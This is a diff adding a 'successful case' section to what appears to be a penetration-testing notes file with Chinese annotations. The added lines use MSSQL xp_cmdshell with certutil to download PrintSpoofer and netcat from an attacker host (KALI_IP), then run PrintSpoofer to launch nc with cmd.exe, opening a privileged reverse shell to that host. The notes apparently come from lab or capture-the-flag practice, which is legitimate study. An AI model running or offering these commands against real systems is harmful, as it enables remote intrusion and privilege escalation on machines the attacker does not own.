@@ -253,5 +253,20 @@ PASS='NewPass123!'
 **Try youself**
 ## Takeaway 
 
+### Important sucecssful case
+
+```
+一下是成功案例
+上传 PrintSpoofer
+```
+EXEC xp_cmdshell 'certutil -urlcache -split -f http://KALI_IP:8000/PrintSpoofer64.exe C:\Users\Public\PrintSpoofer.exe';
+上传nc
+```
+EXEC xp_cmdshell 'certutil -urlcache -split -f http://KALI_IP:8000/nc.exe C:\Users\Public\nc.exe';
+```
+执行， 注意cmd 是当前shell的路径， nc和PrintSpoofer 都用绝对路径运行（这个shell cd 出不去的，所以都用绝对路径）
+```
+EXEC xp_cmdshell 'C:\Users\Public\PrintSpoofer.exe -c "C:\Windows\System32\cmd.exe /c C:\Users\Public\nc.exe KALI_IP 443 -e cmd.exe"';
+```
 
 ## References
